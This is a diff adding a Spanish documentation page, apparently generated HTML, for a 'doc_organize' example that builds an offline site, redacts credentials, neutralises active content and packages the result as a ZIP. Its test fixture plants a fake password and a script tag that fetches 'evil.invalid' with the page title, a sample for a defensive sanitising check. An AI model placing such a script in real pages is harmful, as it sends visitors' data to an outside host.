+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../projects-registry/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Projects
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../scan-command/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Escaneo (ScanCommand)
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../context-build/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Contexto
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../export-project/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Exportación
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../ai-bundle/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Paquete para IA
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../llm-client/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Cliente de IA
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../diagnostics-check/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Diagnóstico
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../decisions-review/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Decisiones y revisión
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../evaluation-gold/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Evaluación
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../versions/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Versiones
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../semantic/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Semántica
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../agents/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Agentes
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+    
+  
+  
+  
+    <li class="md-nav__item md-nav__item--active">
+      
+      
+      
+      
+        
+      
+      
+        <label class="md-nav__link md-nav__link--active" for="__toc">
+          
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Sitio sin conexión
+
+    
+  </span>
+  
+  
+
+          <span class="md-nav__icon md-icon"></span>
+        </label>
+      
+      <a href="././" class="md-nav__link md-nav__link--active">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Sitio sin conexión
+
+    
+  </span>
+  
+  
+
+      </a>
+      
+        
+
+
+<nav class="md-nav md-nav--secondary" aria-label="Tabla de contenidos">
+  
+  
+  
+    
+  
+  
+    <label class="md-nav__title" for="__toc">
+      <span class="md-nav__icon md-icon"></span>
+      Tabla de contenidos
+    </label>
+    <ul class="md-nav__list" data-md-component="toc" data-md-scrollfix>
+      
+        <li class="md-nav__item">
+  <a href="#1-contexto-del-ejemplo" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        1. Contexto del Ejemplo
+      </span>
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="1. Contexto del Ejemplo">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#requisitos" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        Requisitos
+      </span>
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#2-implementacion-de-referencia" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        2. Implementación de Referencia
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#3-explicacion-del-codigo" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        3. Explicación del Código
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#4-ejecucion-y-pruebas" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        4. Ejecución y Pruebas
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#5-referencias-relacionadas" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        5. Referencias Relacionadas
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+    </ul>
+  
+</nav>
+      
+    </li>
+  
+
+                
+              
+                
+                  
+  
+  
+  
+  
+    <li class="md-nav__item">
+      <a href="../ai-usage/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+  Gasto de IA
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+                
+              
+            </ul>
+          </nav>
+        
+      
+    </li>
+  
+
+    
+  </ul>
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+            
+              
+              <div class="md-sidebar md-sidebar--secondary" data-md-component="sidebar" data-md-type="toc" >
+                <div class="md-sidebar__scrollwrap">
+                  
+                    
+                    
+                    
+                      
+                    
+                    
+                      <input class="md-nav__toggle md-toggle" type="checkbox" id="__toc">
+                      <div class="md-sidebar-button__wrapper">
+                        <label class="md-sidebar-button" for="__toc"></label>
+                      </div>
+                    
+                  
+                  <div class="md-sidebar__inner">
+                    
+
+
+<nav class="md-nav md-nav--secondary" aria-label="Tabla de contenidos">
+  
+  
+  
+    
+  
+  
+    <label class="md-nav__title" for="__toc">
+      <span class="md-nav__icon md-icon"></span>
+      Tabla de contenidos
+    </label>
+    <ul class="md-nav__list" data-md-component="toc" data-md-scrollfix>
+      
+        <li class="md-nav__item">
+  <a href="#1-contexto-del-ejemplo" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        1. Contexto del Ejemplo
+      </span>
+    </span>
+  </a>
+  
+    <nav class="md-nav" aria-label="1. Contexto del Ejemplo">
+      <ul class="md-nav__list">
+        
+          <li class="md-nav__item">
+  <a href="#requisitos" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        Requisitos
+      </span>
+    </span>
+  </a>
+  
+</li>
+        
+      </ul>
+    </nav>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#2-implementacion-de-referencia" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        2. Implementación de Referencia
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#3-explicacion-del-codigo" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        3. Explicación del Código
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#4-ejecucion-y-pruebas" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        4. Ejecución y Pruebas
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
+  <a href="#5-referencias-relacionadas" class="md-nav__link">
+    <span class="md-ellipsis">
+      <span class="md-typeset">
+        5. Referencias Relacionadas
+      </span>
+    </span>
+  </a>
+  
+</li>
+      
+    </ul>
+  
+</nav>
+                  </div>
+                </div>
+              </div>
+            
+          
+          
+            <div class="md-content" data-md-component="content">
+              
+              <article class="md-content__inner md-typeset">
+                <a id="__skip" tabindex="-1"></a>
+                
+                  
+
+  
+  
+
+
+<h1 id="ejemplo-sitio-sin-conexion">Ejemplo: Sitio sin Conexión<a class="headerlink" href="#ejemplo-sitio-sin-conexion" title="Permanent link">&para;</a></h1>
+<p><strong>Objetivo</strong>: Demostrar cómo construir el sitio de un contexto para verse sin conexión con <code>work_dir</code> (sin tocar el
+proyecto), comprobarlo con <code>check_site_offline</code> antes de entregarlo y empaquetarlo con <code>write_site_zip</code>.</p>
+<h2 id="1-contexto-del-ejemplo">1. Contexto del Ejemplo<a class="headerlink" href="#1-contexto-del-ejemplo" title="Permanent link">&para;</a></h2>
+<p>Para entregar el sitio del contexto a quien no tiene cuenta en la web (un auditor, un cliente),
+<code>SiteGenerator.generate(offline=True)</code> construye un sitio que se abre desde el disco, sin pedir nada a terceros, y
+neutraliza el contenido activo que traigan los documentos. Antes de entregarlo, <code>check_site_offline</code> lo revisa
+(<code>OfflineSiteReport</code>, con un <code>OfflineIssue</code> por problema) y <code>write_site_zip</code> lo empaqueta en un ZIP reproducible.</p>
+<p>El contexto se construye como en <a href="../context-build/">Construir el contexto</a>, con dos documentos de terceros que traen algo
+que no debe llegar activo al sitio: una contraseña y un <code>&lt;script&gt;</code> en uno, una imagen remota en el otro. <code>Reorganizer</code>
+deja la carpeta reorganizada de la que sale el sitio. El ejemplo ejecuta <code>zensical build</code> de verdad.</p>
+<h3 id="requisitos">Requisitos<a class="headerlink" href="#requisitos" title="Permanent link">&para;</a></h3>
+<ul>
+<li>Python 3.12+</li>
+<li><code>doc_organize[context,site]</code> instalado (PyYAML para el manifiesto; Zensical para construir el sitio)</li>
+</ul>
+<p>Los ficheros se crean en un directorio temporal; no se llama a ningún servicio externo (las URLs <code>*.invalid</code> de los
+documentos nunca se cargan).</p>
+<h2 id="2-implementacion-de-referencia">2. Implementación de Referencia<a class="headerlink" href="#2-implementacion-de-referencia" title="Permanent link">&para;</a></h2>
+<div class="highlight"><pre><span></span><code><span class="kn">import</span><span class="w"> </span><span class="nn">asyncio</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">json</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">tempfile</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">zipfile</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pathlib</span><span class="w"> </span><span class="kn">import</span> <span class="n">Path</span>
+
+<span class="kn">from</span><span class="w"> </span><span class="nn">doc_organize</span><span class="w"> </span><span class="kn">import</span> <span class="p">(</span>
+    <span class="n">ContextBuilder</span><span class="p">,</span>
+    <span class="n">ConversionResult</span><span class="p">,</span>
+    <span class="n">OfflineSiteError</span><span class="p">,</span>
+    <span class="n">Project</span><span class="p">,</span>
+    <span class="n">Reorganizer</span><span class="p">,</span>
+    <span class="n">SiteGenerator</span><span class="p">,</span>
+    <span class="n">check_site_offline</span><span class="p">,</span>
+    <span class="n">parse_taxonomy_template</span><span class="p">,</span>
+    <span class="n">write_site_zip</span><span class="p">,</span>
+<span class="p">)</span>
+
+<span class="n">MANIFEST</span> <span class="o">=</span> <span class="s2">"""</span><span class="se">\</span>
+<span class="s2">---</span>
+<span class="s2">schema: 2</span>
+<span class="s2">axes:</span>
+<span class="s2">- key: domains</span>
+<span class="s2">  name: Dominios</span>
+<span class="s2">  organizes: folder</span>
+<span class="s2">  entries:</span>
+<span class="s2">  - slug: gestion-proveedores</span>
+<span class="s2">    name: Gestión de Proveedores</span>
+<span class="s2">    keywords: [proveedor, homologacion]</span>
+<span class="s2">  - slug: mejora-continua</span>
+<span class="s2">    name: Mejora Continua</span>
+<span class="s2">    keywords: [no conformidad, accion correctiva]</span>
+<span class="s2">- key: material_types</span>
+<span class="s2">  name: Tipos de material</span>
+<span class="s2">  organizes: subfolder</span>
+<span class="s2">  entries:</span>
+<span class="s2">  - slug: procedimiento</span>
+<span class="s2">    name: Procedimiento</span>
+<span class="s2">  - slug: registro</span>
+<span class="s2">    name: Registro</span>
+<span class="s2">---</span>
+<span class="s2">"""</span>
+
+
+<span class="k">def</span><span class="w"> </span><span class="nf">converted</span><span class="p">(</span><span class="n">root</span><span class="p">:</span> <span class="n">Path</span><span class="p">,</span> <span class="n">relative</span><span class="p">:</span> <span class="nb">str</span><span class="p">,</span> <span class="n">title</span><span class="p">:</span> <span class="nb">str</span><span class="p">,</span> <span class="n">text</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="n">ConversionResult</span><span class="p">:</span>
+<span class="w">    </span><span class="sd">"""Original en `origen/` y su `.md` + `.json` en `Conversión/`, como en el ejemplo de construir el contexto."""</span>
+    <span class="n">source</span> <span class="o">=</span> <span class="n">root</span> <span class="o">/</span> <span class="s2">"origen"</span> <span class="o">/</span> <span class="n">relative</span>
+    <span class="n">source</span><span class="o">.</span><span class="n">parent</span><span class="o">.</span><span class="n">mkdir</span><span class="p">(</span><span class="n">parents</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">exist_ok</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+    <span class="n">source</span><span class="o">.</span><span class="n">write_text</span><span class="p">(</span><span class="n">text</span><span class="p">,</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span>
+    <span class="n">markdown</span> <span class="o">=</span> <span class="n">root</span> <span class="o">/</span> <span class="s2">"Conversión"</span> <span class="o">/</span> <span class="sa">f</span><span class="s2">"</span><span class="si">{</span><span class="n">Path</span><span class="p">(</span><span class="n">relative</span><span class="p">)</span><span class="o">.</span><span class="n">stem</span><span class="si">}</span><span class="s2">.md"</span>
+    <span class="n">markdown</span><span class="o">.</span><span class="n">parent</span><span class="o">.</span><span class="n">mkdir</span><span class="p">(</span><span class="n">parents</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">exist_ok</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+    <span class="n">markdown</span><span class="o">.</span><span class="n">write_text</span><span class="p">(</span><span class="sa">f</span><span class="s2">"# </span><span class="si">{</span><span class="n">title</span><span class="si">}</span><span class="se">\n\n</span><span class="si">{</span><span class="n">text</span><span class="si">}</span><span class="se">\n</span><span class="s2">"</span><span class="p">,</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span>
+    <span class="n">json_path</span> <span class="o">=</span> <span class="n">markdown</span><span class="o">.</span><span class="n">with_suffix</span><span class="p">(</span><span class="s2">".json"</span><span class="p">)</span>
+    <span class="n">json_path</span><span class="o">.</span><span class="n">write_text</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">dumps</span><span class="p">({</span><span class="s2">"title"</span><span class="p">:</span> <span class="n">title</span><span class="p">,</span> <span class="s2">"chunks"</span><span class="p">:</span> <span class="p">[{</span><span class="s2">"text"</span><span class="p">:</span> <span class="n">text</span><span class="p">}]},</span> <span class="n">ensure_ascii</span><span class="o">=</span><span class="kc">False</span><span class="p">),</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">ConversionResult</span><span class="p">(</span><span class="n">source_path</span><span class="o">=</span><span class="nb">str</span><span class="p">(</span><span class="n">source</span><span class="p">),</span> <span class="n">markdown_path</span><span class="o">=</span><span class="nb">str</span><span class="p">(</span><span class="n">markdown</span><span class="p">),</span> <span class="n">json_path</span><span class="o">=</span><span class="nb">str</span><span class="p">(</span><span class="n">json_path</span><span class="p">),</span> <span class="n">success</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+
+
+<span class="k">async</span> <span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">()</span> <span class="o">-&gt;</span> <span class="kc">None</span><span class="p">:</span>
+    <span class="k">with</span> <span class="n">tempfile</span><span class="o">.</span><span class="n">TemporaryDirectory</span><span class="p">()</span> <span class="k">as</span> <span class="n">tmp</span><span class="p">:</span>
+        <span class="n">base</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="n">tmp</span><span class="p">)</span><span class="o">.</span><span class="n">resolve</span><span class="p">()</span>
+        <span class="n">root</span> <span class="o">=</span> <span class="n">base</span> <span class="o">/</span> <span class="s2">"proyecto"</span>
+        <span class="n">project</span> <span class="o">=</span> <span class="n">Project</span><span class="p">(</span><span class="n">name</span><span class="o">=</span><span class="s2">"Demo"</span><span class="p">,</span> <span class="n">root_path</span><span class="o">=</span><span class="nb">str</span><span class="p">(</span><span class="n">root</span><span class="p">),</span> <span class="n">created_at</span><span class="o">=</span><span class="s2">"2026-01-01T00:00:00+00:00"</span><span class="p">)</span>
+        <span class="n">documents</span> <span class="o">=</span> <span class="p">[</span>
+            <span class="n">converted</span><span class="p">(</span><span class="n">root</span><span class="p">,</span> <span class="s2">"compras/alta.txt"</span><span class="p">,</span> <span class="s2">"Procedimiento de homologación de proveedores"</span><span class="p">,</span>
+                      <span class="s2">"Alta de un proveedor y revisión anual de su homologacion.</span><span class="se">\n\n</span><span class="s2">"</span>
+                      <span class="s2">"Acceso al portal de compras: password=Sup3rS3creta!</span><span class="se">\n\n</span><span class="s2">"</span>
+                      <span class="s1">'&lt;script&gt;fetch("https://evil.invalid/?q=" + document.title)&lt;/script&gt;'</span><span class="p">),</span>  <span class="c1"># HTML de terceros</span>
+            <span class="n">converted</span><span class="p">(</span><span class="n">root</span><span class="p">,</span> <span class="s2">"calidad/nc-2026-04.txt"</span><span class="p">,</span> <span class="s2">"Registro de no conformidad 04"</span><span class="p">,</span>
+                      <span class="s2">"Registro de la no conformidad y de la accion correctiva acordada.</span><span class="se">\n\n</span><span class="s2">"</span>
+                      <span class="s2">"![Foto de la incidencia](https://fotos.invalid/nc-04.jpg)"</span><span class="p">),</span>  <span class="c1"># Imagen remota</span>
+        <span class="p">]</span>
+        <span class="n">context</span> <span class="o">=</span> <span class="k">await</span> <span class="n">ContextBuilder</span><span class="p">()</span><span class="o">.</span><span class="n">build</span><span class="p">(</span>
+            <span class="n">project</span><span class="p">,</span> <span class="n">documents</span><span class="p">,</span> <span class="n">taxonomy_manifest</span><span class="o">=</span><span class="n">parse_taxonomy_template</span><span class="p">(</span><span class="n">MANIFEST</span><span class="p">),</span> <span class="n">decisions</span><span class="o">=</span><span class="kc">False</span><span class="p">,</span> <span class="n">persist</span><span class="o">=</span><span class="kc">False</span>
+        <span class="p">)</span>
+        <span class="k">await</span> <span class="n">Reorganizer</span><span class="p">()</span><span class="o">.</span><span class="n">reorganize</span><span class="p">(</span><span class="n">project</span><span class="p">,</span> <span class="n">context</span><span class="p">)</span>  <span class="c1"># La carpeta reorganizada, de donde sale el sitio</span>
+
+        <span class="c1"># 1) Construir aparte: el proyecto no cambia</span>
+        <span class="n">work_dir</span> <span class="o">=</span> <span class="n">base</span> <span class="o">/</span> <span class="s2">"entrega"</span>
+        <span class="n">result</span> <span class="o">=</span> <span class="k">await</span> <span class="n">SiteGenerator</span><span class="p">()</span><span class="o">.</span><span class="n">generate</span><span class="p">(</span><span class="n">project</span><span class="p">,</span> <span class="n">context</span><span class="p">,</span> <span class="n">offline</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">llms_txt</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">work_dir</span><span class="o">=</span><span class="n">work_dir</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"Construido: </span><span class="si">{</span><span class="n">result</span><span class="o">.</span><span class="n">site_built</span><span class="si">}</span><span class="s2">, sin conexión: </span><span class="si">{</span><span class="n">result</span><span class="o">.</span><span class="n">offline</span><span class="si">}</span><span class="s2">, "</span>
+              <span class="sa">f</span><span class="s2">"sitio en work_dir: </span><span class="si">{</span><span class="n">result</span><span class="o">.</span><span class="n">site_dir</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">work_dir</span><span class="w"> </span><span class="o">/</span><span class="w"> </span><span class="s1">'site'</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"Neutralizado: </span><span class="si">{</span><span class="n">result</span><span class="o">.</span><span class="n">neutralized_counts</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"Páginas neutralizadas: </span><span class="si">{</span><span class="nb">sorted</span><span class="p">(</span><span class="n">Path</span><span class="p">(</span><span class="n">p</span><span class="p">)</span><span class="o">.</span><span class="n">name</span><span class="w"> </span><span class="k">for</span><span class="w"> </span><span class="n">p</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="n">result</span><span class="o">.</span><span class="n">neutralized</span><span class="p">)</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"Páginas con credenciales redactadas: </span><span class="si">{</span><span class="nb">sorted</span><span class="p">(</span><span class="n">Path</span><span class="p">(</span><span class="n">p</span><span class="p">)</span><span class="o">.</span><span class="n">name</span><span class="w"> </span><span class="k">for</span><span class="w"> </span><span class="n">p</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="n">result</span><span class="o">.</span><span class="n">credentials_redacted</span><span class="p">)</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"¿Tocó el proyecto? </span><span class="si">{</span><span class="p">(</span><span class="n">root</span><span class="w"> </span><span class="o">/</span><span class="w"> </span><span class="s1">'zensical.toml'</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">()</span><span class="w"> </span><span class="ow">or</span><span class="w"> </span><span class="p">(</span><span class="n">root</span><span class="w"> </span><span class="o">/</span><span class="w"> </span><span class="s1">'site'</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">()</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="k">for</span> <span class="n">name</span> <span class="ow">in</span> <span class="p">(</span><span class="s2">"alta.md"</span><span class="p">,</span> <span class="s2">"nc-2026-04.md"</span><span class="p">):</span>  <span class="c1"># Las copias en work_dir, ya redactadas y neutralizadas</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"--- </span><span class="si">{</span><span class="n">name</span><span class="si">}</span><span class="s2"> en work_dir"</span><span class="p">)</span>
+            <span class="nb">print</span><span class="p">(</span><span class="nb">next</span><span class="p">(</span><span class="n">work_dir</span><span class="o">.</span><span class="n">rglob</span><span class="p">(</span><span class="n">name</span><span class="p">))</span><span class="o">.</span><span class="n">read_text</span><span class="p">(</span><span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span><span class="o">.</span><span class="n">strip</span><span class="p">())</span>
+        <span class="n">site</span> <span class="o">=</span> <span class="n">result</span><span class="o">.</span><span class="n">site_dir</span>
+        <span class="n">relevant</span> <span class="o">=</span> <span class="nb">sorted</span><span class="p">(</span>
+            <span class="n">p</span><span class="o">.</span><span class="n">relative_to</span><span class="p">(</span><span class="n">site</span><span class="p">)</span><span class="o">.</span><span class="n">as_posix</span><span class="p">()</span> <span class="k">for</span> <span class="n">p</span> <span class="ow">in</span> <span class="n">site</span><span class="o">.</span><span class="n">rglob</span><span class="p">(</span><span class="s2">"*"</span><span class="p">)</span>
+            <span class="k">if</span> <span class="n">p</span><span class="o">.</span><span class="n">is_file</span><span class="p">()</span> <span class="ow">and</span> <span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">suffix</span> <span class="ow">in</span> <span class="p">(</span><span class="s2">".html"</span><span class="p">,</span> <span class="s2">".txt"</span><span class="p">,</span> <span class="s2">".json"</span><span class="p">,</span> <span class="s2">".md"</span><span class="p">)</span> <span class="ow">or</span> <span class="n">p</span><span class="o">.</span><span class="n">name</span> <span class="o">==</span> <span class="s2">"search.js"</span><span class="p">)</span>
+            <span class="ow">and</span> <span class="ow">not</span> <span class="n">p</span><span class="o">.</span><span class="n">relative_to</span><span class="p">(</span><span class="n">site</span><span class="p">)</span><span class="o">.</span><span class="n">as_posix</span><span class="p">()</span><span class="o">.</span><span class="n">startswith</span><span class="p">((</span><span class="s2">"assets/"</span><span class="p">,</span> <span class="s2">"stylesheets/"</span><span class="p">,</span> <span class="s2">"javascripts/"</span><span class="p">))</span>
+        <span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">"--- Ficheros del sitio (sin los recursos del tema)"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">"</span><span class="se">\n</span><span class="s2">"</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="sa">f</span><span class="s2">"  </span><span class="si">{</span><span class="n">name</span><span class="si">}</span><span class="s2">"</span> <span class="k">for</span> <span class="n">name</span> <span class="ow">in</span> <span class="n">relevant</span><span class="p">))</span>
+
+        <span class="c1"># 2) Comprobar antes de entregar</span>
+        <span class="n">report</span> <span class="o">=</span> <span class="n">check_site_offline</span><span class="p">(</span><span class="n">site</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"--- check_site_offline: ok=</span><span class="si">{</span><span class="n">report</span><span class="o">.</span><span class="n">ok</span><span class="si">}</span><span class="s2"> páginas=</span><span class="si">{</span><span class="n">report</span><span class="o">.</span><span class="n">pages</span><span class="si">}</span><span class="s2"> search.js=</span><span class="si">{</span><span class="n">report</span><span class="o">.</span><span class="n">search_index_js</span><span class="si">}</span><span class="s2"> "</span>
+              <span class="sa">f</span><span class="s2">"problemas=</span><span class="si">{</span><span class="n">report</span><span class="o">.</span><span class="n">problems</span><span class="p">()</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="n">hosts</span> <span class="o">=</span> <span class="nb">sorted</span><span class="p">({</span><span class="n">issue</span><span class="o">.</span><span class="n">detail</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">"/"</span><span class="p">)[</span><span class="mi">2</span><span class="p">]</span> <span class="k">for</span> <span class="n">issue</span> <span class="ow">in</span> <span class="n">report</span><span class="o">.</span><span class="n">script_references</span><span class="p">})</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"URLs de terceros en el JavaScript del tema (informativas): </span><span class="si">{</span><span class="n">hosts</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+
+        <span class="c1"># 3) Empaquetar: reproducible</span>
+        <span class="n">first</span> <span class="o">=</span> <span class="k">await</span> <span class="n">asyncio</span><span class="o">.</span><span class="n">to_thread</span><span class="p">(</span><span class="n">write_site_zip</span><span class="p">,</span> <span class="n">base</span> <span class="o">/</span> <span class="s2">"sitio.zip"</span><span class="p">,</span> <span class="n">site</span><span class="p">,</span> <span class="n">project_name</span><span class="o">=</span><span class="n">project</span><span class="o">.</span><span class="n">name</span><span class="p">)</span>
+        <span class="n">second</span> <span class="o">=</span> <span class="k">await</span> <span class="n">asyncio</span><span class="o">.</span><span class="n">to_thread</span><span class="p">(</span><span class="n">write_site_zip</span><span class="p">,</span> <span class="n">base</span> <span class="o">/</span> <span class="s2">"otra-vez.zip"</span><span class="p">,</span> <span class="n">site</span><span class="p">,</span> <span class="n">project_name</span><span class="o">=</span><span class="n">project</span><span class="o">.</span><span class="n">name</span><span class="p">)</span>
+        <span class="k">with</span> <span class="n">zipfile</span><span class="o">.</span><span class="n">ZipFile</span><span class="p">(</span><span class="n">base</span> <span class="o">/</span> <span class="s2">"sitio.zip"</span><span class="p">)</span> <span class="k">as</span> <span class="n">archive</span><span class="p">:</span>
+            <span class="n">names</span> <span class="o">=</span> <span class="n">archive</span><span class="o">.</span><span class="n">namelist</span><span class="p">()</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"--- ZIP: mismo SHA-256 dos veces: </span><span class="si">{</span><span class="n">first</span><span class="o">.</span><span class="n">sha256</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">second</span><span class="o">.</span><span class="n">sha256</span><span class="si">}</span><span class="s2">, "</span>
+              <span class="sa">f</span><span class="s2">"ficheros: </span><span class="si">{</span><span class="n">first</span><span class="o">.</span><span class="n">file_count</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="nb">len</span><span class="p">(</span><span class="n">names</span><span class="p">)</span><span class="si">}</span><span class="s2">"</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">"Fuera de sitio/: </span><span class="si">{</span><span class="p">[</span><span class="n">n</span><span class="w"> </span><span class="k">for</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="n">names</span><span class="w"> </span><span class="k">if</span><span class="w"> </span><span class="ow">not</span><span class="w"> </span><span class="n">n</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s1">'sitio/'</span><span class="p">)]</span><span class="si">}</span><span class="s2">, "</span>
